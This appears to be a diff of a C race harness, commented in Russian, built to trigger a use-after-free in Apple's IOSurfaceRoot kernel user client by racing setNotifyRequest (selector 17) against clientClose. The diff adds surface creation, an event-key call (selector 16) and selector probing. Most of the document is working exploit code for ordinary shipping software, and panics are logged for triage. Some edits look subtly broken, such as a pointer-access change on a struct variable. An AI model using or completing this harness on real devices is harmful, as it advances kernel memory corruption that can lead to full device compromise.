@@ -1,22 +1,27 @@
 /*
- race_harness.c — стенд гонки «вставка узла notify vs clientClose» (IOSurfaceRoot).
- Теория (полный разбор — README.md, отчёт IOSurfaceRoot_unregister_analysis_27.0.1):
-  clientClose (entry 0x1d9f6c, замок-флаг uc+0xF0) шагом 3 (0x1d4ff4, lock 0x150)
- удаляет ВСЕ узлы client из реестра root+0x188, но НЕ снимает async references:
- юзерклиент удерживается wake-port'ом зарегистрированного async-вызова.
-  setNotifyRequest (селектор 17, обёртка 0x1d8584 -> register 0x1d4d80, lock 0x150)
- НЕ проверяет флаг uc+0xF0 и НЕ делает retain: узел node+0x58=client вставляется
- в root+0x188 (str x24,[x25] @ 0x1d4e50) даже на уже ЗАКРЫТОМ, но живом клиенте.
-  DefaultLocking (start: 'IOUserClientDefaultLocking'/'...SingleThreadExternalMethod')
- лишь СТАВИТ externalMethod В ОЧЕРЕДЬ ЗА clientClose: in-flight вставка исполняется
- ПОСЛЕ возврата clientClose -> узел-сирота; разрушение wake port снимает async refs
- -> uc free -> node+0x58 висит -> сигнальный путь 0x1debd8 (Lock/Unlock) = UAF.
- Окно t1..t3 (возврат clientClose -> free uc) полностью управляется нами через
- время жизни wake port. Прогон протоколируется так, чтобы после паники
- classify_panic.py сопоставил её с итерацией/фазой/задержкой.
- RACE_STUB (Linux/CI): детерминированная модель ядра (реестр узлов, DefaultLocking-
- очередь, время жизни uc по async refs, сигнальный обход) — проверяет сам движок,
- персистирование и возобновление без устройства.
+race_harness.c — стенд гонки «вставка узла notify vs clientClose» (IOSurfaceRoot).
+Теория (полный разбор — README.md, отчёт IOSurfaceRoot_unregister_analysis_27.0.1):
+ clientClose (entry 0x1d9f6c, замок-флаг uc+0xF0) шагом 3 (0x1d4ff4, lock 0x150)
+удаляет ВСЕ узлы client из реестра root+0x188, но НЕ снимает async references:
+юзерклиент удерживается wake-port'ом зарегистрированного async-вызова.
+ setNotifyRequest (селектор 17, обёртка 0x1d8584 → register 0x1d4d80, lock 0x150)
+НЕ проверяет флаг uc+0xF0 и НЕ делает retain: узел node+0x58=client вставляется
+в root+0x188 (str x24,[x25] @ 0x1d4e50) даже на уже ЗАКРЫТОМ, но живом клиенте.
+ DefaultLocking (start: 'IOUserClientDefaultLocking'/'...SingleThreadExternalMethod')
+лишь СТАВИТ externalMethod В ОЧЕРЕДЬ ЗА clientClose: in-flight вставка исполняется
+ПОСЛЕ возврата clientClose → узел-сирота; разрушение wake port снимает async refs
+→ uc free → node+0x58 висит → сигнальный путь 0x1debd8 (Lock/Unlock) = UAF.
+Диспетчеризация (расшифровано 2026-12-05 по probe с устройства):
+externalMethod → externalMethodHelper(таблица A@0x82d09d8, 60×0x28; заявлены
+счётчики входа). Entitlement com.apple.(private|developer).gpu-restricted
+переключает на таблицу B со стабами 0x1d96f4 → 0xE00002E2. Селектора 17
+заявлена форма: struct24 вход + 1 async ref + 0 scalars (см. rh_probe_selectors).
+Окно t1..t3 (возврат clientClose → free uc) полностью управляется нами через
+время жизни wake port. Прогон протоколируется так, чтобы после паники
+classify_panic.py сопоставил её с итерацией/фазой/задержкой.
+RACE_STUB (Linux/CI): детерминированная модель ядра (реестр узлов, DefaultLocking-
+очередь, время жизни uc по async refs, сигнальный обход) — проверяет сам движок,
+персистирование и возобновление без устройства.
 */
 #include "race_harness.h"
 #include <stdio.h>
@@ -30,7 +35,7 @@
 #include <unistd.h>
 #include "rh_barrier.h"
 
-/* ================= portability ======================================== */
+/* ================= портability ======================================== */
 #if defined(RACE_STUB)
 #define RH_KERNEL_MODEL 1
 #else
@@ -239,8 +244,7 @@ static int model_set_notify(model_client_t *cl, int hold_alive) {
     pthread_mutex_lock(&M.mtx);
     if (cl->freed) { pthread_mutex_unlock(&M.mtx); return RH_KERN_UC_FREED; }
     if (cl->close_started && !M.close_done) {
-        /* DefaultLocking: встанем в очередь ЗА clientClose */
-        M.queue_at_close = 1;
+        M.queue_at_close = 1;   /* DefaultLocking: встанем в очередь ЗА clientClose */
         pthread_mutex_unlock(&M.mtx);
         return RH_KERN_SUCCESS;
     }
@@ -350,30 +354,92 @@ static rh_conn_t kern_open(void) {
     return &g_conn;
 }
 
+/* Сделать поверхность публичным API (retained! держим живой до sel 16/17). */
+static IOSurfaceRef rh_make_surface(void) {
+    CFStringRef k[4] = { kIOSurfaceWidth, kIOSurfaceHeight,
+                         kIOSurfaceBytesPerRow, kIOSurfacePixelFormat };
+    int32_t v32[4] = { 64, 64, 256, (int32_t)'BGRA' };
+    CFNumberRef n[4];
+    const void *kv[4], *vv[4];
+    CFDictionaryRef d;
+    IOSurfaceRef s;
+    int i;
+    for (i = 0; i < 4; i++) {
+        n[i] = CFNumberCreate(NULL, kCFNumberSInt32Type, &v32[i]);
+        kv[i] = k[i]; vv[i] = n[i];
+    }
+    d = CFDictionaryCreate(NULL, kv, vv, 4,
+                           &kCFTypeDictionaryKeyCallBacks,
+                           &kCFTypeDictionaryValueCallBacks);
+    for (i = 0; i < 4; i++) if (n[i]) CFRelease(n[i]);
+    s = d ? IOSurfaceCreate(d) : NULL;
+    if (d) CFRelease(d);
+    return s;
+}
+
+/* sel 16: по surface id → event key (guard 0x1d850c → 0x1dc780-кластер). */
+static int rh_get_event_key(io_connect_t c, uint32_t surface_id, uint64_t *key_out) {
+    uint32_t in = surface_id;              /* structureInput, 4 байта */
+    uint64_t out[2]; uint32_t outcnt = 2;
+    uint8_t outbuf[16]; size_t outbufsz = sizeof outbuf;
+    kern_return_t kr;
+    kr = IOConnectCallMethod(c, 16, NULL, 0, &in, sizeof in,
+                             out, &outcnt, outbuf, &outbufsz);
+    if (kr == KERN_SUCCESS && key_out) {
+        if (outcnt >= 1) *key_out = out[0];            /* вывод через scalar out */
+        else if (outbufsz >= 8) memcpy(key_out, outbuf, 8); /* или через struct out */
+        else *key_out = 0;
+    }
+    return (kr == KERN_SUCCESS) ? RH_KERN_SUCCESS : -(int)kr;
+}
+
+/* sel 17: async setNotifyRequest — заявлено «0 scalars, struct 24Б, 1 async ref». */
 static int rh_call_set_notify_raw(io_connect_t c, mach_port_t wake,
-                                  uint32_t sel, uint64_t handle, uint64_t refcon,
+                                  uint32_t sel, uint64_t key, uint64_t refcon,
                                   int with_wake) {
     uint64_t ref[1] = { refcon };
-    uint64_t sc[2] = { handle, refcon };
-    uint64_t out[8]; uint32_t outcnt = 8;
+    uint64_t in[3] = { 0, key, refcon };    /* dataStruct[0], [8]=ключ, [0x10] */
+    uint64_t out[2]; uint32_t outcnt = 2;
     kern_return_t kr;
     if (with_wake)
         kr = IOConnectCallAsyncMethod(c, sel, wake, ref, 1,
-                                      sc, 2, NULL, 0, out, &outcnt, NULL, NULL);
+                                      NULL, 0, in, sizeof in,
+                                      out, &outcnt, NULL, NULL);
     else
-        kr = IOConnectCallMethod(c, sel, sc, 2, NULL, 0, out, &outcnt, NULL, NULL);
+        kr = IOConnectCallMethod(c, sel, NULL, 0, in, sizeof in,
+                                 out, &outcnt, NULL, NULL);
     return (kr == KERN_SUCCESS) ? RH_KERN_SUCCESS : -(int)kr;
 }
 
 int rh_user_set_notify_override(unsigned conn, unsigned sel,
-                                uint64_t event_handle, uint64_t refcon) {
+                                uint64_t event_key, uint64_t refcon) {
     return rh_call_set_notify_raw((io_connect_t)(uintptr_t)conn, g_conn.wake,
-                                  sel ? sel : 17, event_handle, refcon, 1);
+                                  sel ? sel : 17, event_key, refcon, 1);
 }
 
+/* Полный поток: surface → sel 16 (event key) → sel 17 (async setNotify). */
 static int kern_set_notify(rh_conn_t c) {
     (void)c;
-    return rh_user_set_notify_override((unsigned)(uintptr_t)g_conn.conn, 17, 0, 0x41414141);
+    IOSurfaceRef s = rh_make_surface();
+    uint32_t sid = s ? IOSurfaceGetID(s) : 0;
+    uint64_t key = 0;
+    int rc;
+    if (!sid) {
+        rlog("set_notify: IOSurfaceCreate не дал id");
+        if (s) CFRelease(s);
+        return -1;
+    }
+    rc = rh_get_event_key(g_conn.conn, sid, &key);
+    if (rc != RH_KERN_SUCCESS) {
+        rlog("set_notify: sel16(surface 0x%x) rc=%d (0x%x)", sid, rc, -rc);
+        CFRelease(s);
+        return rc;
+    }
+    rlog("set_notify: sel16 → event key 0x%llx", (unsigned long long)key);
+    rc = rh_user_set_notify_override((unsigned)(uintptr_t)g_conn.conn, 17,
+                                     key, 0x41414141);
+    CFRelease(s);
+    return rc;
 }
 
 static int kern_close(rh_conn_t c) {
@@ -385,13 +451,11 @@ static int kern_close(rh_conn_t c) {
 static void kern_release_wake(rh_conn_t c) {
     (void)c;
     if (g_conn.wake_valid) {
-        /* no-senders на receive right -> ядро снимает async refs -> release uc */
         mach_port_mod_refs(mach_task_self(), g_conn.wake, MACH_PORT_RIGHT_SEND, -1);
         mach_port_mod_refs(mach_task_self(), g_conn.wake, MACH_PORT_RIGHT_RECEIVE, -1);
         g_conn.wake_valid = 0;
         g_conn.wake = MACH_PORT_NULL;
     }
-    /* отпускаем и порт коннекта: последний держатель uc */
     if (g_conn.conn != MACH_PORT_NULL) {
         mach_port_deallocate(mach_task_self(), g_conn.conn);
         g_conn.conn = MACH_PORT_NULL;
@@ -510,7 +574,7 @@ static int run_one_iteration(const rh_cfg_t *cfg, uint64_t delay_us, int *out_ma
 
     if (want_p2) {
         c.set2_ret = kern_set_notify(c.conn);
-        rlog("P2 set_notify post-close rc=%d", c.set2_ret);
+        rlog("P2 set_notify post-close rc=%d", c->set2_ret);
         if (c.set2_ret == RH_KERN_SUCCESS) *out_mask |= OUT_WIN_P2_RC0;
         else                              *out_mask |= OUT_PORT_DEAD;
     }
@@ -634,7 +698,7 @@ void rh_deinit(void) {
 
 /* ================= probe: калибровка селекторов ======================= */
 int rh_probe_selectors(void) {
-    rlog("=== PROBE selectors 13..19 ===");
+    rlog("=== PROBE: формы по таблице диспетчеризации (0x2C2=форма не та) ===");
 #if !RH_KERNEL_MODEL
     io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
                                                    IOServiceMatching("IOSurfaceRoot"));
@@ -648,30 +712,78 @@ int rh_probe_selectors(void) {
     kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &wake);
     mach_port_insert_right(mach_task_self(), wake, wake, MACH_MSG_TYPE_MAKE_SEND);
     
-    for (uint32_t sel = 13; sel <= 19; sel++) {
-        for (int variant = 0; variant < 3; variant++) {
+    uint32_t sid;
+    IOSurfaceRef surf = rh_make_surface();
+    sid = surf ? IOSurfaceGetID(surf) : 0;
+    rlog("probe: surface id = 0x%x", sid);
+    
+    uint64_t key = 0;
+    {   /* sel 16: struct{uint32 sid} вход; вывод — scalar или struct */
+        uint32_t in = sid;
+        uint64_t out[2]; uint32_t on = 2;
+        uint8_t ob[16]; size_t obsz = sizeof ob;
+        kern_return_t k1 = IOConnectCallMethod(c, 16, NULL, 0, &in, sizeof in,
+                                               out, &on, ob, &obsz);
+        rlog("probe sel=16 struct4+scalout2      rc=0x%x out0=0x%llx ob0=0x%llx",
+             k1, on ? (unsigned long long)out[0] : 0ull,
+             obsz >= 8 ? (unsigned long long)*(uint64_t *)ob : 0ull);
+        if (k1 == KERN_SUCCESS) key = on ? out[0] : 0;
+        else { /* вариант: async sel 16 */
             uint64_t ref[1] = { 0x1234 };
-            uint64_t sc[3] = { 0, 0x1234, 0 };
-            uint64_t out[8]; uint32_t outcnt = 8;
-            const char *vname;
-            
-            if (variant == 0)      vname = "async sc{handle,refcon}";
-            else if (variant == 1) vname = "async sc{refcon}";
-            else                   vname = "async struct16";
-            
-            kern_return_t k =
-                IOConnectCallAsyncMethod(c, sel, wake, ref, 1,
-                                         sc, (variant == 1) ? 1 : 2,
-                                         (variant == 2) ? sc : NULL,
-                                         (variant == 2) ? sizeof sc : 0,
-                                         out, &outcnt, NULL, NULL);
-                                         
-            rlog("probe sel=%u %-26s rc=0x%x out0=0x%llx",
-                 sel, vname, k, outcnt ? (unsigned long long)out[0] : 0ull);
+            uint64_t out2[2]; uint32_t on2 = 2;
+            uint8_t ob2[16]; size_t ob2sz = sizeof ob2;
+            kern_return_t k2 = IOConnectCallAsyncMethod(c, 16, wake, ref, 1,
+                                                        NULL, 0, &in, sizeof in,
+                                                        out2, &on2, ob2, &ob2sz);
+            rlog("probe sel=16 async struct4      rc=0x%x out0=0x%llx",
+                 k2, on2 ? (unsigned long long)out2[0] : 0ull);
+            if (k2 == KERN_SUCCESS) key = on2 ? out2[0] : 0;
         }
+        rlog("probe: event key = 0x%llx", (unsigned long long)key);
+    }
+    {   /* sel 13: заявлен struct ~40Б */
+        uint64_t in[5] = { 0, 0, 0, 0, 0 };
+        uint64_t out[2]; uint32_t on = 2;
+        kern_return_t k = IOConnectCallMethod(c, 13, NULL, 0, in, sizeof in,
+                                              out, &on, NULL, NULL);
+        rlog("probe sel=13 struct40            rc=0x%x", k);
+    }
+    {   /* sel 14/15: 2 scalars */
+        uint64_t sc[2] = { sid, 0 };
+        uint64_t out[2]; uint32_t on = 2;
+        kern_return_t k = IOConnectCallMethod(c, 14, sc, 2, NULL, 0,
+                                              out, &on, NULL, NULL);
+        rlog("probe sel=14 scalars2            rc=0x%x out0=0x%llx",
+             k, on ? (unsigned long long)out[0] : 0ull);
+        k = IOConnectCallMethod(c, 15, sc, 2, NULL, 0, out, &on, NULL, NULL);
+        rlog("probe sel=15 scalars2            rc=0x%x", k);
+    }
+    {   /* sel 17: три варианта заявленных форм */
+        uint64_t ref[1] = { 0x41414141 };
+        uint64_t in24[3] = { 0, key, 0x41414141 };
+        uint64_t sc3[3] = { 0, key, 0x41414141 };
+        uint64_t out[2]; uint32_t on = 2;
+        kern_return_t k;
+        k = IOConnectCallAsyncMethod(c, 17, wake, ref, 1, NULL, 0,
+                                     in24, sizeof in24, out, &on, NULL, NULL);
+        rlog("probe sel=17 async struct24      rc=0x%x", k);
+        k = IOConnectCallAsyncMethod(c, 17, wake, ref, 1, sc3, 3,
+                                     NULL, 0, out, &on, NULL, NULL);
+        rlog("probe sel=17 async scalars3      rc=0x%x", k);
+        k = IOConnectCallAsyncMethod(c, 17, wake, ref, 1, sc3, 3,
+                                     in24, sizeof in24, out, &on, NULL, NULL);
+        rlog("probe sel=17 async sc3+struct24  rc=0x%x", k);
+    }
+    {   /* sel 18: struct24 с ключом */
+        uint64_t in24[3] = { 0, key, 0 };
+        uint64_t out[2]; uint32_t on = 2;
+        kern_return_t k = IOConnectCallMethod(c, 18, NULL, 0, in24, sizeof in24,
+                                              out, &on, NULL, NULL);
+        rlog("probe sel=18 struct24            rc=0x%x", k);
     }
     
     IOServiceClose(c);
+    if (surf) CFRelease(surf);
     mach_port_mod_refs(mach_task_self(), wake, MACH_PORT_RIGHT_SEND, -1);
     mach_port_mod_refs(mach_task_self(), wake, MACH_PORT_RIGHT_RECEIVE, -1);
 #endif
